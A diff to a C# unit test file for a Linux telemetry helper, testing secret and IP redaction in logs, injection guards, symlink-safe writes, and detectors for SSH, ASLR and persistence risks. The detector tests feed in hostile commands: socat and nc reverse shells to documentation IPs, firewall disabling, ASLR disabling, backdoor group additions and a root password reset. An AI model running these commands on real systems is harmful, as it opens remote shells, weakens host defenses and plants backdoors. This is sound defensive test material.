@@ -153,7 +153,7 @@ public sealed class LinuxTelemetryHelperTests
         string raw = string.Join('\n', new[]
         {
             "line 1 old",
-            "line 2 user=/home/nuns/.config/secret.json https://admin:Secret99@198.51.100.77/hook",
+            "line 2 user=/home/sampleuser/.config/secret.json https://admin:Secret99@198.51.100.77/hook",
             "line 3 Kernel 6.8.0.45 Authorization: Bearer abcdef123456 --api-key mykey99 password=pass! 198.51.100.77 127.0.0.1"
         });
 
@@ -161,7 +161,7 @@ public sealed class LinuxTelemetryHelperTests
 
         Assert.DoesNotContain("line 1 old", sanitized);
         Assert.Contains("/home/<USER>/.config/secret.json", sanitized);
-        Assert.DoesNotContain("nuns", sanitized);
+        Assert.DoesNotContain("sampleuser", sanitized);
         Assert.DoesNotContain("admin:Secret99", sanitized);
         Assert.Contains("https://[REDACTED]@[REDACTED-IP]/hook", sanitized);
         Assert.Contains("Kernel 6.8.0.45", sanitized);
@@ -377,7 +377,7 @@ public sealed class LinuxTelemetryHelperTests
     public void SanitizeLinuxLogs_And_CsvCell_HandleIpv6IdempotentHomePythonCradleAndSecrets()
     {
         string raw =
-            "time=10:12:45 home=/home/abdelrahman/bin win=C:\\Users\\nuns\\a.txt pub=C:\\Users\\Public\\ok.sh\n" +
+            "time=10:12:45 home=/home/abdelrahman/bin win=C:\\Users\\sampleuser\\a.txt pub=C:\\Users\\Public\\ok.sh\n" +
             "peer=[2001:db8::1]:443 mapped=::ffff:203.0.113.9 lo=::1 fe=fe80::1 mlo=::ffff:127.0.0.1";
         string clean = LinuxTelemetryHelper.SanitizeLinuxLogs(raw, maxLines: 10);
 
@@ -523,5 +523,447 @@ public sealed class LinuxTelemetryHelperTests
         Assert.Contains("pipe-to-shell", advRes.Status);
         Assert.Contains("defense-tamper", advRes.Status);
         Assert.Contains("privilege-backdoor", advRes.Status);
+    }
+
+    [Fact]
+    public void Cycle248_SanitizeLogsAndMarkdownAuditGuardDottedIpsOidsPrivateKeysAndInjection()
+    {
+        string raw =
+            "journal_203.0.113.5.log oid=1.2.3.4.5 Kernel 6.8.10.200 --private-key pk777 " +
+            "[secret=s555] bad=999.999.999.999";
+        string cleaned = LinuxTelemetryHelper.SanitizeLinuxLogs(raw, maxLines: 5);
+
+        Assert.DoesNotContain("203.0.113.5", cleaned);
+        Assert.Contains("journal_[REDACTED-IP].log", cleaned);
+        Assert.Contains("1.2.3.4.5", cleaned);
+        Assert.Contains("Kernel 6.8.10.200", cleaned);
+        Assert.Contains("999.999.999.999", cleaned);
+        Assert.DoesNotContain("pk777", cleaned);
+        Assert.DoesNotContain("s555", cleaned);
+        Assert.Contains("[secret=[REDACTED]]", cleaned);
+
+        Assert.Equal("'=1+2 line2", LinuxTelemetryHelper.SanitizeCsvCell("\t=1+2\nline2"));
+        Assert.Equal("line1 line2", LinuxTelemetryHelper.SanitizeCsvCell("\tline1\nline2"));
+
+        var snap = new PCMan.Linux.Models.LinuxSnapshot(
+            "Ubuntu\n# H1", "6.8.10", false, "Ryzen`CPU", 22.5, 51.0, 2400, 1200,
+            "Radeon", 10.0, 45.0, 512, 4096, 4.5, 16.0, 28.1, "92% AC 203.0.113.9", 95);
+        var checks = new[]
+        {
+            new PCMan.Linux.Models.LinuxSecurityCheckItem("Firewall`1", "OK\n## Fake", true)
+        };
+        string md = LinuxTelemetryHelper.BuildLinuxAuditMarkdown(snap, checks, "line1\n```\n# Injected\n203.0.113.88");
+        Assert.DoesNotContain("\n# H1", md);
+        Assert.DoesNotContain("\n## Fake", md);
+        Assert.DoesNotContain("Ryzen`CPU", md);
+        Assert.DoesNotContain("203.0.113.9", md);
+        Assert.DoesNotContain("203.0.113.88", md);
+        Assert.Contains("'''\n# Injected", md);
+    }
+
+    [Fact]
+    public void Cycle269_JsonPrivacySymlinkSafeCleanerFiniteParsersAndSshdDropIns()
+    {
+        string rawJson = """{"win":"C:\\Users\\abdelrahman\\docs","nix":"/home/abdelrahman/logs","token":"sec_tok_999","sg":"SG.PrefixToken123456.s4","Authorization":"Bearer br_secret_token_1"}""";
+        string cleanedOnce = LinuxTelemetryHelper.SanitizeLinuxLogs(rawJson, maxLines: 5);
+        string cleanedTwice = LinuxTelemetryHelper.SanitizeLinuxLogs(cleanedOnce, maxLines: 5);
+        Assert.Equal(cleanedOnce, cleanedTwice);
+
+        using var doc = System.Text.Json.JsonDocument.Parse(cleanedOnce);
+        Assert.Equal(@"C:\Users\<USER>\docs", doc.RootElement.GetProperty("win").GetString());
+        Assert.Equal("/home/<USER>/logs", doc.RootElement.GetProperty("nix").GetString());
+        Assert.Equal("[REDACTED]", doc.RootElement.GetProperty("token").GetString());
+        Assert.Equal("[REDACTED]", doc.RootElement.GetProperty("sg").GetString());
+        Assert.Equal("Bearer [REDACTED]", doc.RootElement.GetProperty("Authorization").GetString());
+
+        Assert.Equal((0, 0, 0), LinuxTelemetryHelper.ParseProcMemInfo(new[] { "MemTotal: NaN kB", "MemAvailable: NaN kB" }));
+        var gpu = LinuxTelemetryHelper.ParseNvidiaSmiCsv("RTX 4060, NaN, inf, -10, NaN");
+        Assert.NotNull(gpu);
+        Assert.Equal(("RTX 4060", 0, 0, 0, 0), gpu!.Value);
+
+        var (sshOk, sshStatus) = LinuxTelemetryHelper.EvaluateSshdConfigSources(
+            new[] { "PasswordAuthentication yes" },
+            "PermitRootLogin no\nPasswordAuthentication no\n");
+        Assert.False(sshOk);
+        Assert.Contains("PasswordAuthentication yes", sshStatus);
+
+        string root = Path.Combine(Path.GetTempPath(), $"pcman_linux_c269_{Guid.NewGuid():N}");
+        string externalKeep = Path.Combine(root, "external_keep");
+        string staging = Path.Combine(root, "staging");
+        string subCache = Path.Combine(staging, "cache");
+        try
+        {
+            Directory.CreateDirectory(externalKeep);
+            Directory.CreateDirectory(subCache);
+            string keepFile = Path.Combine(externalKeep, "important.txt");
+            File.WriteAllText(keepFile, "KEEP_SAFE");
+            string junkFile = Path.Combine(subCache, "thumb.png");
+            File.WriteAllText(junkFile, "junk");
+            string nestedLink = Path.Combine(subCache, "linked_keep");
+
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{nestedLink}\" \"{externalKeep}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(nestedLink, externalKeep);
+            }
+
+            long removed = LinuxTelemetryHelper.CleanDirectorySafeNoSymlinkFollow(staging);
+            Assert.True(removed >= 2);
+            Assert.False(Directory.Exists(nestedLink));
+            Assert.False(Directory.Exists(subCache));
+            Assert.True(File.Exists(keepFile));
+            Assert.Equal("KEEP_SAFE", File.ReadAllText(keepFile));
+        }
+        finally
+        {
+            if (Directory.Exists(root))
+            {
+                Directory.Delete(root, recursive: true);
+            }
+        }
+    }
+
+    [Fact]
+    public void Cycle298_ParensRedactionKbdInteractiveSshAndSocatTests()
+    {
+        string raw = @"(/home/abdelrahman/bin) (C:\Users\abdelrahman\linux.log) (token=secret999) (Bearer tokSec123) SG.abcdefgh.ijkl";
+        string clean = LinuxTelemetryHelper.SanitizeLinuxLogs(raw);
+        Assert.Equal(clean, LinuxTelemetryHelper.SanitizeLinuxLogs(clean));
+        Assert.Contains("(/home/<USER>/bin)", clean);
+        Assert.Contains(@"(C:\Users\<USER>\linux.log)", clean);
+        Assert.Contains("(token=[REDACTED])", clean);
+        Assert.Contains("(Bearer [REDACTED])", clean);
+        Assert.DoesNotContain("SG.abcdefgh.ijkl", clean);
+
+        var (sshOk, sshStatus) = LinuxTelemetryHelper.EvaluateSshdHardening(
+            "PermitRootLogin no\nPasswordAuthentication no\nKbdInteractiveAuthentication yes\n");
+        Assert.False(sshOk);
+        Assert.Contains("KbdInteractiveAuthentication yes", sshStatus);
+
+        var (persOk, persStatus) = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(
+            "* * * * * socat tcp-connect:198.51.100.10:4444 exec:/bin/sh,pty");
+        Assert.False(persOk);
+        Assert.Contains("reverse-shell", persStatus);
+    }
+
+    [Fact]
+    public void Cycle343_ExtendedSecretsSuidDumpableAndAccentHexValidation_AreEnforced()
+    {
+        string raw = "x-auth-token: xaSec11 session_token=stSec22 id_token=idSec33 csrf_token=csSec44 proxy_password=pxSec55 smtp_pass=smSec66 db_password=dbSec77";
+        string clean = LinuxTelemetryHelper.SanitizeLinuxLogs(raw);
+        Assert.Equal(clean, LinuxTelemetryHelper.SanitizeLinuxLogs(clean));
+        Assert.DoesNotContain("xaSec11", clean);
+        Assert.DoesNotContain("stSec22", clean);
+        Assert.DoesNotContain("idSec33", clean);
+        Assert.DoesNotContain("csSec44", clean);
+        Assert.DoesNotContain("pxSec55", clean);
+        Assert.DoesNotContain("smSec66", clean);
+        Assert.DoesNotContain("dbSec77", clean);
+        Assert.Contains("proxy_password=[REDACTED]", clean);
+        Assert.Contains("db_password=[REDACTED]", clean);
+
+        var (suidOk, suidStatus) = LinuxTelemetryHelper.EvaluateKernelSuidDumpable("0\n");
+        Assert.True(suidOk);
+        Assert.Contains("Disabled", suidStatus);
+
+        var (suidBad, suidBadStatus) = LinuxTelemetryHelper.EvaluateKernelSuidDumpable("2");
+        Assert.False(suidBad);
+        Assert.Contains("Allowed", suidBadStatus);
+
+        Assert.Equal("#FF2A85", LinuxTelemetryHelper.SanitizeAccentHex(" #ff2a85 "));
+        Assert.Equal("#00E5FF", LinuxTelemetryHelper.SanitizeAccentHex("invalid-color"));
+    }
+
+    [Fact]
+    public void Cycle377_RedactsNonnumericPortXsrfZoneIpv6_AndBlocksSymlinkSettingsWrites()
+    {
+        string raw =
+            "InvalidURL: nonnumeric port: 'alice:SuperPass99@198.51.100.42' " +
+            "x-csrf-token: xcs11 csrftoken=dj22 X-XSRF-Token: ax33 " +
+            "peer=[2001:4860:4860::8888%eth0] loop=[::1%lo]";
+        string clean = LinuxTelemetryHelper.SanitizeLinuxLogs(raw);
+        Assert.Equal(clean, LinuxTelemetryHelper.SanitizeLinuxLogs(clean));
+        Assert.DoesNotContain("alice", clean);
+        Assert.DoesNotContain("SuperPass99", clean);
+        Assert.DoesNotContain("xcs11", clean);
+        Assert.DoesNotContain("dj22", clean);
+        Assert.DoesNotContain("ax33", clean);
+        Assert.DoesNotContain("2001:4860:4860::8888", clean);
+        Assert.Contains("[REDACTED-IP]", clean);
+        Assert.Contains("[::1%lo]", clean);
+
+        Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath("/tmp/bad\nfile.json"));
+
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_linux_c377_{Guid.NewGuid():N}");
+        string realDir = Path.Combine(tempDir, "real_cfg");
+        string linkDir = Path.Combine(tempDir, "link_cfg");
+        Directory.CreateDirectory(realDir);
+        string realSettings = Path.Combine(realDir, "settings.json");
+        string linkSettings = Path.Combine(linkDir, "settings.json");
+        try
+        {
+            File.WriteAllText(realSettings, "{\"keep\":true}");
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{linkDir}\" \"{realDir}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(linkDir, realDir);
+            }
+
+            Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath(linkSettings));
+            var svc = new PCMan.Linux.Services.LinuxSystemService(linkSettings);
+            svc.SaveSettings(new PCMan.Linux.Models.LinuxSettings(CpuCapPercent: 75, AutoCoolTempC: 70, ThemeAccentHex: "#FF2A85"));
+            Assert.Equal("{\"keep\":true}", File.ReadAllText(realSettings));
+        }
+        finally
+        {
+            if (Directory.Exists(linkDir)) Directory.Delete(linkDir, recursive: false);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLinuxLogs_ApiKey_ZoneIpv6_And_SettingsLoad_Cycle401()
+    {
+        const string raw =
+            "Authorization: ApiKey Secret~Key_987654 " +
+            "Proxy-Authorization: Api-Key Proxy~Secret_1234 " +
+            "standalone ApiKey standalone~Key12345 " +
+            "X-XSRF-Token: xsrf_abc99 " +
+            "remote=2001:4860:4860::8888%eth0 mapped=::ffff:203.0.113.5%eth0 local=fe80::1%eth0";
+
+        string once = LinuxTelemetryHelper.SanitizeLinuxLogs(raw, maxLines: 0);
+        string twice = LinuxTelemetryHelper.SanitizeLinuxLogs(once, maxLines: 0);
+        Assert.Equal(once, twice);
+        Assert.DoesNotContain("Secret~Key_987654", once);
+        Assert.DoesNotContain("Proxy~Secret_1234", once);
+        Assert.DoesNotContain("standalone~Key12345", once);
+        Assert.DoesNotContain("xsrf_abc99", once);
+        Assert.DoesNotContain("2001:4860:4860::8888", once);
+        Assert.DoesNotContain("203.0.113.5", once);
+        Assert.DoesNotContain("[REDACTED-IP]%eth0", once);
+        Assert.Contains("fe80::1%eth0", once);
+
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_linux_c401_{Guid.NewGuid():N}");
+        string realDir = Path.Combine(tempDir, "real_cfg");
+        string linkDir = Path.Combine(tempDir, "link_cfg");
+        Directory.CreateDirectory(realDir);
+        string realSettings = Path.Combine(realDir, "settings.json");
+        string linkSettings = Path.Combine(linkDir, "settings.json");
+        File.WriteAllText(realSettings, "{\"CpuCapPercent\":55,\"AutoCoolTempC\":91,\"ThemeAccentHex\":\"#112233\"}");
+        try
+        {
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{linkDir}\" \"{realDir}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(linkDir, realDir);
+            }
+
+            var svc = new PCMan.Linux.Services.LinuxSystemService(linkSettings);
+            var loaded = svc.LoadSettings();
+            Assert.NotEqual(55, loaded.CpuCapPercent);
+            Assert.NotEqual("#112233", loaded.ThemeAccentHex);
+            svc.SaveSettings(new PCMan.Linux.Models.LinuxSettings(CpuCapPercent: 80, AutoCoolTempC: 72, ThemeAccentHex: "#FF2A85"));
+            Assert.Contains("\"CpuCapPercent\":55", File.ReadAllText(realSettings));
+        }
+        finally
+        {
+            if (Directory.Exists(linkDir)) Directory.Delete(linkDir, recursive: false);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public async Task SanitizeLogs_ApiKeyGuard_FailClosedSymlink_BoundedRead_And_AtomicWrite_Cycle425()
+    {
+        const string sample =
+            "token=ApiKey Secret~Key_1234 " +
+            "hdr=Api-Key Proxy~Secret_99, " +
+            "standalone ApiKey standAlone~Key123 " +
+            "--api-key=cliSecret99, " +
+            "-api-key singleHyphen99 " +
+            "note=the apikey is missing";
+
+        string once = LinuxTelemetryHelper.SanitizeLinuxLogs(sample, maxLines: 0);
+        Assert.Equal(once, LinuxTelemetryHelper.SanitizeLinuxLogs(once, maxLines: 0));
+        Assert.DoesNotContain("Secret~Key_1234", once);
+        Assert.DoesNotContain("Proxy~Secret_99", once);
+        Assert.DoesNotContain("standAlone~Key123", once);
+        Assert.DoesNotContain("cliSecret99", once);
+        Assert.DoesNotContain("singleHyphen99", once);
+        Assert.Contains("token=ApiKey [REDACTED]", once);
+        Assert.Contains("--api-key [REDACTED],", once);
+        Assert.Contains("-api-key [REDACTED]", once);
+        Assert.Contains("the apikey is missing", once);
+
+        Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath(null));
+        Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath(string.Empty));
+        Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath("   "));
+        Assert.True(LinuxTelemetryHelper.HasSymlinkOrReparseInPath("/tmp/bad\x01file.json"));
+
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_linux_c425_{Guid.NewGuid():N}");
+        string realDir = Path.Combine(tempDir, "real_cfg");
+        string linkDir = Path.Combine(tempDir, "link_cfg");
+        Directory.CreateDirectory(realDir);
+        try
+        {
+            string nestedSync = Path.Combine(tempDir, "nested", "sync.txt");
+            LinuxTelemetryHelper.WriteAtomicUtf8Text(nestedSync, "hello sync");
+            Assert.Equal("hello sync", LinuxTelemetryHelper.ReadSafeTextFile(nestedSync, maxBytes: 64));
+            Assert.Throws<InvalidDataException>(() => LinuxTelemetryHelper.ReadSafeTextFile(nestedSync, maxBytes: 4));
+
+            string nestedAsync = Path.Combine(tempDir, "nested", "async.md");
+            await LinuxTelemetryHelper.WriteAtomicUtf8TextAsync(nestedAsync, "hello async report");
+            Assert.Equal("hello async report", LinuxTelemetryHelper.ReadSafeTextFile(nestedAsync, maxBytes: 64));
+            Assert.Equal("hello as", LinuxTelemetryHelper.ReadSharedTextSafe(nestedAsync, maxBytes: 8));
+
+            string bigSettings = Path.Combine(tempDir, "oversized_settings.json");
+            File.WriteAllText(bigSettings, "{\"CpuCapPercent\":55,\"Pad\":\"" + new string('x', (1024 * 1024) + 64) + "\"}");
+            Assert.Throws<InvalidDataException>(() => LinuxTelemetryHelper.ReadSafeTextFile(bigSettings, maxBytes: 1024 * 1024));
+            var svc = new PCMan.Linux.Services.LinuxSystemService(bigSettings);
+            var fallback = svc.LoadSettings();
+            Assert.Equal(85, fallback.CpuCapPercent);
+
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{linkDir}\" \"{realDir}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(linkDir, realDir);
+            }
+
+            string symlinkTarget = Path.Combine(linkDir, "blocked.txt");
+            Assert.Throws<UnauthorizedAccessException>(() => LinuxTelemetryHelper.WriteAtomicUtf8Text(symlinkTarget, "blocked"));
+            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => LinuxTelemetryHelper.WriteAtomicUtf8TextAsync(symlinkTarget, "blocked"));
+        }
+        finally
+        {
+            if (Directory.Exists(linkDir)) Directory.Delete(linkDir, recursive: false);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLogs_HyphenBearerProse_ToctouReadSafe_And_ModernLinuxPersistence_Cycle456()
+    {
+        const string sample =
+            "node[foo-Bearer tokNode88] " +
+            "[203.0.113.55-Bearer tokSecret77] " +
+            "--api-key=cliSec99, " +
+            "-token singleHyphen99 " +
+            "non-bearer header non-bearer check-up non-secret value non-secret=keepme post-token summary";
+
+        string once = LinuxTelemetryHelper.SanitizeLinuxLogs(sample, maxLines: 0);
+        Assert.Equal(once, LinuxTelemetryHelper.SanitizeLinuxLogs(once, maxLines: 0));
+        Assert.DoesNotContain("tokNode88", once);
+        Assert.DoesNotContain("tokSecret77", once);
+        Assert.DoesNotContain("cliSec99", once);
+        Assert.DoesNotContain("singleHyphen99", once);
+        Assert.DoesNotContain("203.0.113.55", once);
+        Assert.Contains("node[foo-Bearer [REDACTED]]", once);
+        Assert.Contains("[[REDACTED-IP]-Bearer [REDACTED]]", once);
+        Assert.Contains("--api-key [REDACTED],", once);
+        Assert.Contains("-token [REDACTED]", once);
+        Assert.Contains("non-bearer header", once);
+        Assert.Contains("non-bearer check-up", once);
+        Assert.Contains("non-secret value", once);
+        Assert.Contains("non-secret=keepme", once);
+        Assert.Contains("post-token summary", once);
+
+        var (nftOk, nftStatus) = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks("ExecStart=/usr/sbin/nft flush ruleset");
+        Assert.False(nftOk);
+        Assert.Contains("defense-tamper", nftStatus);
+
+        var (privOk, privStatus) = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks("@reboot root usermod -aG sudo backdooruser");
+        Assert.False(privOk);
+        Assert.Contains("privilege-backdoor", privStatus);
+    }
+
+    [Fact]
+    public void SanitizeLogs_QueryAmpAuthHyphen_Aslr_And_PersistenceRules_Cycle523()
+    {
+        // 1. URL query secret scrubbing preserves '&next=...' while redacting auth= and compound hyphenated secrets, keeping non-auth=keep
+        const string sample =
+            "https://example.org/cb?token=secVal99&next=dashboard&non-auth=keep&auth=RealAuth77 " +
+            "app-token=HyphenTok88 helper-203.0.113.77-token=secretVal99.sh " +
+            "Bearer tokBearer99&keep=1 --api-key cliSec99&stay=1";
+        string cleaned = LinuxTelemetryHelper.SanitizeLinuxLogs(sample, maxLines: 0);
+        Assert.DoesNotContain("secVal99", cleaned);
+        Assert.DoesNotContain("RealAuth77", cleaned);
+        Assert.DoesNotContain("HyphenTok88", cleaned);
+        Assert.DoesNotContain("secretVal99", cleaned);
+        Assert.DoesNotContain("tokBearer99", cleaned);
+        Assert.DoesNotContain("cliSec99", cleaned);
+        Assert.DoesNotContain("203.0.113.77", cleaned);
+        Assert.Contains("token=[REDACTED]&next=dashboard&non-auth=keep&auth=[REDACTED]", cleaned);
+        Assert.Contains("app-token=[REDACTED]", cleaned);
+        Assert.Contains("helper-[REDACTED-IP]-token=[REDACTED]", cleaned);
+        Assert.Contains("Bearer [REDACTED]&keep=1", cleaned);
+        Assert.Contains("--api-key [REDACTED]&stay=1", cleaned);
+
+        // 2. ASLR hardening check (/proc/sys/kernel/randomize_va_space)
+        var (aslrOk, aslrMsg) = LinuxTelemetryHelper.EvaluateKernelAslr("2");
+        Assert.True(aslrOk);
+        Assert.Contains("Full ASLR", aslrMsg);
+        var (aslrBad, _) = LinuxTelemetryHelper.EvaluateKernelAslr("0");
+        Assert.False(aslrBad);
+
+        // 3. Expanded Linux reverse-shell, python cradle, firewall/ASLR tamper, and backdoor privilege rules
+        foreach (string cmd in new[]
+        {
+            "mkfifo /tmp/f; cat /tmp/f | /bin/sh -i | nc 203.0.113.5 4444 > /tmp/f",
+            "python3 -c 'import subprocess,os; subprocess.call([\"/bin/sh\"])'",
+            "ExecStart=/usr/sbin/iptables -P INPUT ACCEPT",
+            "ExecStart=/usr/bin/systemctl mask firewalld",
+            "echo 0 > /proc/sys/kernel/randomize_va_space",
+            "@reboot root gpasswd -a baduser wheel",
+            "echo 'root:pwn' | chpasswd",
+        })
+        {
+            var (ok, status) = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(cmd);
+            Assert.False(ok);
+            Assert.Contains("HIGH", status);
+        }
     }
 }
